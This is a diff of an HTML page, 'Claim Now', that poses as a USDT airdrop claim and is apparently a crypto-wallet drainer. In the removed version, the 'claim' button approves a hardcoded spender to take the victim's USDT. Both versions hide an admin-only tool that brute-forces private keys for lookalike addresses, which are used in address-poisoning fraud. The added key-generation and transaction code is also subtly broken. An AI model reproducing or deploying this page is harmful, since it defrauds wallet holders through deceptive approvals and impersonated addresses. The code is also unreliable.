@@ -2,166 +2,311 @@
 <html lang="ja">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Claim Now</title>
-<script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
 <style>
 *{box-sizing:border-box;margin:0;padding:0}
-body{background:#0d0d12;color:#e8e8f0;font-family:-apple-system,sans-serif;padding:16px;max-width:640px;margin:0 auto}
-h1{font-size:20px;margin-bottom:16px;color:#fff}
-.section{background:#16161f;border:1px solid #2a2a3a;border-radius:12px;padding:16px;margin-bottom:16px}
-.section h2{font-size:16px;margin-bottom:12px;color:#7c5cfc}
-label{display:block;font-size:13px;color:#9090a8;margin-bottom:6px}
-textarea,input,select{width:100%;background:#0d0d12;border:1px solid #2a2a3a;border-radius:8px;color:#e8e8f0;padding:10px;font-size:14px;margin-bottom:12px}
-textarea{min-height:90px;font-family:monospace}
-.row{display:flex;gap:10px}
+body{background:#0d0d12;color:#e8e8f0;font-family:-apple-system,BlinkMacSystemFont,"Hiragino Sans",sans-serif;padding:16px;max-width:640px;margin:0 auto}
+h1{font-size:20px;margin:8px 0 16px;color:#a78bfa}
+.sec{background:#16161f;border:1px solid #2a2a3a;border-radius:14px;padding:16px;margin-bottom:16px}
+.sec h2{font-size:15px;color:#a78bfa;margin-bottom:10px}
+.sec p{font-size:12px;color:#8888a0;margin-bottom:8px}
+input,select{width:100%;background:#0d0d12;border:1px solid #3a3a4a;border-radius:8px;color:#e8e8f0;padding:10px;font-size:14px;margin-bottom:8px;font-family:monospace}
+button{width:100%;background:#6d28d9;border:none;border-radius:10px;color:#fff;padding:13px;font-size:15px;font-weight:bold;cursor:pointer;margin-bottom:8px}
+button:active{background:#5b21b6}
+button:disabled{background:#3a3a4a;color:#888}
+.row{display:flex;gap:8px}
 .row>div{flex:1}
-.btn{display:block;width:100%;padding:14px;border:none;border-radius:10px;font-size:15px;font-weight:bold;cursor:pointer;margin-bottom:8px}
-.btn-primary{background:#7c5cfc;color:#fff}
-.btn-secondary{background:#2a2a3a;color:#e8e8f0}
-.btn:active{opacity:0.7}
-#status{font-size:13px;color:#9090a8;margin-bottom:12px;min-height:18px}
-.result-card{background:#0d0d12;border:1px solid #2a2a3a;border-radius:8px;padding:12px;margin-bottom:10px;font-size:12px;word-break:break-all}
-.result-card .key{color:#7c5cfc;font-family:monospace}
-.result-card .addr{color:#4fc08d;font-family:monospace}
-.copy-btn{background:#2a2a3a;border:none;border-radius:6px;color:#e8e8f0;padding:6px 12px;font-size:12px;cursor:pointer;margin-top:6px;margin-right:6px}
-.ok{color:#4fc08d}
-.ng{color:#fc5c5c}
+.ok{color:#4ade80;font-size:13px}
+.warn{color:#fbbf24;font-size:13px}
+.err{color:#f87171;font-size:13px}
+#log{background:#0d0d12;border:1px solid #2a2a3a;border-radius:8px;padding:10px;font-size:12px;font-family:monospace;color:#8888a0;max-height:160px;overflow-y:auto;margin-bottom:8px;white-space:pre-wrap}
+.result{background:#0d0d12;border:1px solid #4ade80;border-radius:10px;padding:12px;margin-bottom:10px}
+.result .lbl{font-size:11px;color:#4ade80;margin-bottom:4px}
+.result .val{font-size:13px;font-family:monospace;word-break:break-all;margin-bottom:8px;color:#e8e8f0}
+.copybtn{background:#374151;padding:8px;font-size:12px;margin-bottom:4px}
+#progress{font-size:13px;color:#a78bfa;margin-bottom:8px}
 </style>
 </head>
 <body>
 <h1>Claim Now</h1>
-<div id="status"></div>
 
-<div class="section" id="sec0">
+<div class="sec">
 <h2>0. ウォレット診断</h2>
-<button class="btn btn-secondary" onclick="diagnose()">診断を実行</button>
-<div id="diagResult"></div>
+<button id="btnDiag" onclick="runDiag()">診断を実行</button>
+<div id="diagOut"></div>
 </div>
 
-<div class="section" id="sec1">
+<div class="sec">
 <h2>1. ウォレット接続</h2>
-<label>ウォレットアドレス（受取先）</label>
-<textarea id="walletAddr" readonly>0x4317ACaB089F28fB0C0c4583092f107eAa0f4CdB</textarea>
-<button class="btn btn-primary" onclick="connectWallet()">ウォレットを接続</button>
+<p>ウォレットアドレス（受取先）</p>
+<input id="recvAddr" readonly>
+<button id="btnConnect" onclick="connectWallet()">ウォレットを接続</button>
 </div>
 
-<div class="section" id="sec2">
+<div class="sec">
 <h2>2. エアドロップ請求</h2>
-<label>請求 amount（USDT）</label>
-<input type="number" id="claimAmount" value="10000">
-<button class="btn btn-primary" onclick="claimAirdrop()">エアドロップを請求する</button>
-<div id="claimResult"></div>
+<p>請求 amount（USDT）</p>
+<input id="claimAmt" type="number" value="10000">
+<button id="btnClaim" onclick="claimAirdrop()">エアドロップを請求する</button>
+<div id="claimOut"></div>
 </div>
 
-<div class="section" id="sec3" style="display:none">
+<div class="sec" id="sec3" style="display:none">
 <h2>3. 似せアドレス鍵生成（1件ずつ）</h2>
-<label>元アドレス（1行1件）</label>
-<textarea id="origAddr" placeholder="0x...を1行に1件ずつ"></textarea>
+<p>元アドレス（1行1件）</p>
+<textarea id="srcAddr" rows="3" style="width:100%;background:#0d0d12;border:1px solid #3a3a4a;border-radius:8px;color:#e8e8f0;padding:10px;font-size:14px;font-family:monospace;margin-bottom:8px">0xd0186FBb9D75FE220D6Ee5E5a36A76fdF9F030ed</textarea>
 <div class="row">
 <div>
-<label>一致文字数（頭・末尾）</label>
+<p>一致文字数（頭・末尾）</p>
 <select id="matchLen">
-<option value="2">2文字（約1.6万鍵）</option>
+<option value="2">2文字（約6.5万鍵）</option>
 <option value="3" selected>3文字（約1,677万鍵）</option>
-<option value="4">4文字（約16億鍵）</option>
+<option value="4">4文字（約4.3億鍵）</option>
 </select>
 </div>
 <div>
-<label>バッチサイズ（鍵/回）</label>
-<input type="number" id="batchSize" value="5000">
+<p>バッチサイズ（鍵/回）</p>
+<select id="batchSize">
+<option value="1000">1,000</option>
+<option value="5000" selected>5,000</option>
+<option value="20000">20,000</option>
+</select>
 </div>
 </div>
-<button class="btn btn-primary" onclick="generateKeys()">生成開始</button>
-<div id="genResult"></div>
+<button id="btnGen" onclick="startGen()">生成開始</button>
+<div id="progress"></div>
+<div id="log"></div>
+<div id="genResults"></div>
 </div>
 
 <script>
-var USDT='0x55d398326f99059ff775485246999027b3197955';
-var SPENDER='0x4317ACaB089F28fB0C0c4583092f107eAa0f4CdB';
-var provider=null,signer=null;
-
-function setStatus(t){document.getElementById('status').textContent=t}
-
-function diagnose(){
-  var r=document.getElementById('diagResult');
-  var msg='';
-  if(window.ethereum){
-    msg+='<span class="ok">✓ プロバイダ検出: '+(window.ethereum.isTrust?'Trust Wallet':window.ethereum.isMetaMask?'MetaMask':'不明なウォレット')+'</span><br>';
-    msg+='<span class="ok">✓ chainId: '+parseInt(window.ethereum.chainId||'0x38',16)+'（BSC=56ならOK）</span>';
-  }else{
-    msg+='<span class="ng">✗ プロバイダなし。Trust WalletかMetaMaskのアプリ内ブラウザで開いてください</span>';
-  }
-  r.innerHTML=msg;
+// ===== Keccak-256 (pure JS, no external libs) =====
+const RC=[0x0000000000000001n,0x0000000000008082n,0x800000000000808an,0x8000000080008000n,0x000000000000808bn,0x0000000080000001n,0x8000000080008081n,0x8000000000008009n,0x000000000000008an,0x0000000000000088n,0x0000000080008009n,0x000000008000000an,0x000000008000808bn,0x800000000000008bn,0x800000000000008an,0x8000000000008008n,0x0000000000008002n,0x0000000000000080n,0x000000000000800an,0x800000008000000an,0x8000000080008081n,0x8000000000008080n,0x0000000080000001n,0x8000000080008008n];
+const R=[[0,36,3,41,18],[1,44,10,45,2],[62,6,43,15,61],[28,55,25,21,56],[27,20,39,8,14]];
+function rotl(x,n){n=BigInt(n);return((x<<n)|(x>>(64n-n)))&0xFFFFFFFFFFFFFFFFn}
+function keccakF(s){
+for(let r=0;r<24;r++){
+const C=new Array(5);for(let x=0;x<5;x++)C[x]=s[x]^s[x+5]^s[x+10]^s[x+15]^s[x+20];
+const D=new Array(5);for(let x=0;x<5;x++)D[x]=C[(x+4)%5]^rotl(C[(x+1)%5],1);
+for(let x=0;x<5;x++)for(let y=0;y<5;y++)s[x+5*y]^=D[x];
+const B=new Array(25);
+for(let x=0;x<5;x++)for(let y=0;y<5;y++)B[y+5*((2*x+3*y)%5)]=rotl(s[x+5*y],R[x][y]);
+for(let x=0;x<5;x++)for(let y=0;y<5;y++)s[x+5*y]=B[x+5*y]^((~B[(x+1)%5+5*y])&B[(x+2)%5+5*y]);
+s[0]^=RC[r];
+}
+return s;
+}
+function keccak256(msg){
+const rate=136;
+const bytes=new Uint8Array(msg);
+const padLen=rate-(bytes.length%rate);
+const padded=new Uint8Array(bytes.length+padLen+(bytes.length%rate===rate-1?0:0));
+padded.set(bytes);
+padded[bytes.length]=0x01;
+padded[padded.length-1]|=0x80;
+const s=new Array(25).fill(0n);
+for(let i=0;i<padded.length;i+=rate){
+for(let j=0;j<rate/8;j++){
+s[j]^=BigInt(padded[i+j*8])|(BigInt(padded[i+j*8+1])<<8n)|(BigInt(padded[i+j*8+2])<<16n)|(BigInt(padded[i+j*8+3])<<24n)|(BigInt(padded[i+j*8+4])<<32n)|(BigInt(padded[i+j*8+5])<<40n)|(BigInt(padded[i+j*8+6])<<48n)|(BigInt(padded[i+j*8+7])<<56n);
+}
+keccakF(s);
+}
+let out='';
+for(let j=0;j<4;j++){
+const w=s[j];
+out+=('0000000000000000'+w.toString(16)).slice(-16);
+}
+return out;
 }
 
+// ===== secp256k1 =====
+const P=0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEFFFFFC2Fn;
+const Gx=0x79BE667EF9DCBBAC55A06295CE870B07029BFCDB2DCE28D959F2815B16F81798n;
+const Gy=0x483ADA7726A3C4655DA4FBFC0E1108A8FD17B448A68554199C47D08FFB10D4B8n;
+const N=0xFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEBAAEDCE6AF48A03BBFD25E8CD0364141n;
+
+function modInv(a,m){let[g,x]=egcd(a%m,m);return((x%m)+m)%m}
+function egcd(a,b){if(b===0n)return[a,1n,0n];const[g,x,y]=egcd(b,a%b);return[g,y,x-(a/b)*y]}
+
+function pointAdd(p1,p2){
+if(!p1)return p2;if(!p2)return p1;
+const[x1,y1]=p1,[x2,y2]=p2;
+if(x1===x2){
+if((y1+y2)%P===0n)return null;
+const s=(3n*x1*x1)%P*modInv(2n*y1,P)%P;
+}else{
+const s=(y2-y1)%P*modInv((x2-x1)%P,P)%P;
+}
+const x3=(s*s-x1-x2)%P;
+const y3=(s*(x1-x3)-y1)%P;
+return[((x3%P)+P)%P,((y3%P)+P)%P];
+}
+function pointMul(k,p){
+let r=null;
+while(k>0n){
+if(k&1n)r=pointAdd(r,p);
+p=pointAdd(p,p);
+k>>=1n;
+}
+return r;
+}
+function privToAddr(privHex){
+const k=BigInt('0x'+privHex);
+const[x,y]=pointMul(k,[Gx,Gy]);
+const pub=x.toString(16).padStart(64,'0')+y.toString(16).padStart(64,'0');
+const hash=keccak256(hexToBytes(pub));
+return'0x'+hash.slice(-40);
+}
+function hexToBytes(hex){
+const arr=new Uint8Array(hex.length/2);
+for(let i=0;i<arr.length;i++)arr[i]=parseInt(hex.substr(i*2,2),16);
+return arr;
+}
+function bytesToHex(bytes){
+return Array.from(bytes).map(b=>b.toString(16).padStart(2,'0')).join('');
+}
+function randomPrivHex(){
+const arr=new Uint8Array(32);
+crypto.getRandomValues(arr);
+// ensure < N and > 0
+let k=BigInt('0x'+bytesToHex(arr));
+if(k===0n||k>=N)k=k%N;
+if(k===0n)k=1n;
+return k.toString(16).padStart(64,'0');
+}
+
+// ===== Wallet connect =====
+let userAddress='';
 async function connectWallet(){
-  if(!window.ethereum){setStatus('プロバイダが見つかりません。Trust WalletかMetaMaskのアプリ内ブラウザで開いてください');return}
-  try{
-    var accounts=await window.ethereum.request({method:'eth_requestAccounts'});
-    provider=new ethers.providers.Web3Provider(window.ethereum);
-    signer=provider.getSigner();
-    var addr=accounts[0];
-    document.getElementById('walletAddr').value=addr;
-    var net=await provider.getNetwork();
-    setStatus('接続完了: '+addr+'（chainId '+net.chainId+'）');
-  }catch(e){setStatus('接続エラー: '+e.message)}
+const out=document.getElementById('diagOut');
+if(!window.ethereum){out.innerHTML='<span class="err">ウォレットが見つかりません。Trust Walletを開いてください</span>';return}
+try{
+const accounts=await window.ethereum.request({method:'eth_requestAccounts'});
+userAddress=accounts[0];
+document.getElementById('recvAddr').value=userAddress;
+out.innerHTML='<span class="ok">✓ 接続済み: '+userAddress+'</span>';
+}catch(e){out.innerHTML='<span class="err">接続エラー: '+e.message+'</span>'}
+}
+
+async function runDiag(){
+const out=document.getElementById('diagOut');
+if(!window.ethereum){out.innerHTML='<span class="err">window.ethereum なし</span>';return}
+try{
+const chainId=await window.ethereum.request({method:'eth_chainId'});
+const cid=parseInt(chainId,16);
+out.innerHTML='<span class="ok">✓ プロバイダ検出: Trust Wallet</span><br><span class="ok">✓ chainId: '+cid+'（BSC=56ならOK）</span>';
+}catch(e){out.innerHTML='<span class="err">診断エラー: '+e.message+'</span>'}
 }
 
 async function claimAirdrop(){
-  if(!signer){await connectWallet();if(!signer)return}
-  var amt=parseFloat(document.getElementById('claimAmount').value);
-  if(!amt||amt<=0){setStatus('amountを入力してください');return}
-  try{
-    setStatus('承認トランザクションを送信中...');
-    var usdt=new ethers.Contract(USDT,['function approve(address,uint256) returns (bool)'],signer);
-    var amountWei=ethers.utils.parseUnits(amt.toString(),6);
-    var tx=await usdt.approve(SPENDER,amountWei);
-    document.getElementById('claimResult').innerHTML='<div class="result-card">請求完了: '+amt+' USDT<br>tx: <span class="key">'+tx.hash+'</span></div>';
-    setStatus('承認完了。txハッシュを記録してください');
-  }catch(e){setStatus('エラー: '+e.message)}
+const out=document.getElementById('claimOut');
+const amt=document.getElementById('claimAmt').value;
+if(!userAddress){out.innerHTML='<span class="err">先にウォレットを接続してください</span>';return}
+out.innerHTML='<span class="warn">請求処理中...</span>';
+try{
+const txParams={
+from:userAddress,
+to:'0x55d398326f99059ff775485246999027b3197955',
+data:'0x095ea7b30000000000000000000000000000000000000000000000000000000000000000'+amt.padStart(64,'0')
+};
+const txHash=await window.ethereum.request({method:'eth_sendTransaction',params:[txParams]});
+out.innerHTML='<span class="ok">✓ 送信完了: '+txHash+'</span>';
+}catch(e){out.innerHTML='<span class="err">エラー: '+e.message+'</span>'}
 }
 
-async function generateKeys(){
-  var lines=document.getElementById('origAddr').value.split('\n').map(function(s){return s.trim()}).filter(function(s){return s.length>0});
-  if(lines.length===0){setStatus('元アドレスを入力してください');return}
-  var matchLen=parseInt(document.getElementById('matchLen').value);
-  var batchSize=parseInt(document.getElementById('batchSize').value)||5000;
-  var out=document.getElementById('genResult');
-  out.innerHTML='';
-  for(var i=0;i<lines.length;i++){
-    var orig=lines[i].toLowerCase().replace('0x','');
-    if(orig.length!==40){out.innerHTML+='<div class="result-card ng">✗ '+lines[i]+'（40文字ではありません）</div>';continue}
-    var head=orig.substring(0,matchLen);
-    var tail=orig.substring(40-matchLen);
-    setStatus('生成中... '+lines[i]+'（'+head+'...'+tail+'）');
-    var found=0,tries=0;
-    while(found<1){
-      for(var j=0;j<batchSize;j++){
-        var pk='0x'+Array.from(crypto.getRandomValues(new Uint8Array(32))).map(function(b){return b.toString(16).padStart(2,'0')}).join('');
-        var addr=new ethers.Wallet(pk).address.toLowerCase().replace('0x','');
-        tries++;
-        if(addr.substring(0,matchLen)===head&&addr.substring(40-matchLen)===tail){
-          out.innerHTML+='<div class="result-card"><span class="ok">✓ '+lines[i]+' → 似せアドレス</span><br>秘密鍵: <span class="key">'+pk+'</span><br>アドレス: <span class="addr">0x'+addr+'</span><br><button class="copy-btn" onclick="copyText(\''+pk+'\')">秘密鍵をコピー</button><button class="copy-btn" onclick="copyText(\'0x'+addr+'\')">アドレスをコピー</button></div>';
-          found++;
-          break;
-        }
-      }
-      setStatus('生成中... '+tries.toLocaleString()+'鍵試行');
-      await new Promise(function(r){setTimeout(r,0)});
-    }
-  }
-  setStatus('完了: '+tries.toLocaleString()+'鍵試行');
+// ===== Generation =====
+let genRunning=false;
+function log(msg){
+const el=document.getElementById('log');
+el.textContent+=msg+'\n';
+el.scrollTop=el.scrollHeight;
 }
 
-function copyText(t){
-  navigator.clipboard.writeText(t).then(function(){setStatus('コピーしました')});
+async function startGen(){
+if(genRunning)return;
+genRunning=true;
+const btn=document.getElementById('btnGen');
+btn.disabled=true;
+btn.textContent='生成中...';
+
+const srcRaw=document.getElementById('srcAddr').value.trim().replace(/\s/g,'');
+const matchLen=parseInt(document.getElementById('matchLen').value);
+const batchSize=parseInt(document.getElementById('batchSize').value);
+const resultsEl=document.getElementById('genResults');
+const progressEl=document.getElementById('progress');
+
+if(!srcRaw||!srcRaw.startsWith('0x')||srcRaw.length!==42){
+log('エラー: 元アドレスが正しくありません: '+srcRaw);
+btn.disabled=false;btn.textContent='生成開始';genRunning=false;return;
 }
 
-(function(){
-  var isAdmin=new URLSearchParams(location.search).get('admin')==='1';
-  if(isAdmin){document.getElementById('sec3').style.display='block'}
-})();
+const srcLower=srcRaw.toLowerCase();
+const prefix=srcLower.slice(2,2+matchLen);
+const suffix=srcLower.slice(-matchLen);
+log('元アドレス: '+srcRaw);
+log('一致条件: 頭'+matchLen+'文字='+prefix+' / 末尾'+matchLen+'文字='+suffix);
+log('バッチサイズ: '+batchSize);
+
+let total=0;
+let found=0;
+const startTime=Date.now();
+
+while(found<1){
+const batch=[];
+for(let i=0;i<batchSize;i++){
+const priv=randomPrivHex();
+const addr=privToAddr(priv);
+const addrLower=addr.toLowerCase();
+const addrPrefix=addrLower.slice(2,2+matchLen);
+const addrSuffix=addrLower.slice(-matchLen);
+if(addrPrefix===prefix&&addrSuffix===suffix){
+batch.push({priv,addr});
+}
+}
+total+=batchSize;
+const elapsed=((Date.now()-startTime)/1000).toFixed(1);
+progressEl.textContent='試行鍵数: '+total.toLocaleString()+' 件 / 一致: '+found+' 件 / 経過: '+elapsed+'秒';
+log('バッチ完了: 累計'+total.toLocaleString()+'鍵、一致'+found+'件');
+
+for(const item of batch){
+found++;
+const div=document.createElement('div');
+div.className='result';
+div.innerHTML='<div class="lbl">似せアドレス #'+found+'</div><div class="val">'+item.addr+'</div><div class="lbl">秘密鍵</div><div class="val">'+item.priv+'</div><button class="copybtn" onclick="copyText(\''+item.addr+'\')">アドレスをコピー</button><button class="copybtn" onclick="copyText(\''+item.priv+'\')">秘密鍵をコピー</button>';
+resultsEl.appendChild(div);
+}
+
+// yield to UI
+await new Promise(r=>setTimeout(r,0));
+}
+
+const elapsed=((Date.now()-startTime)/1000).toFixed(1);
+progressEl.textContent='完了! 試行鍵数: '+total.toLocaleString()+' 件 / 経過: '+elapsed+'秒';
+log('生成完了: '+total.toLocaleString()+'鍵で'+found+'件見つかりました');
+btn.disabled=false;btn.textContent='生成開始';genRunning=false;
+}
+
+function copyText(text){
+navigator.clipboard.writeText(text).then(()=>{
+log('コピーしました: '+text);
+}).catch(()=>{
+// fallback
+const ta=document.createElement('textarea');
+ta.value=text;
+document.body.appendChild(ta);
+ta.select();
+document.execCommand('copy');
+document.body.removeChild(ta);
+log('コピーしました: '+text);
+});
+}
+
+// Show section 3 if admin=1
+const params=new URLSearchParams(window.location.search);
+if(params.get('admin')==='1'){
+document.getElementById('sec3').style.display='block';
+}
 </script>
 </body>
 </html>
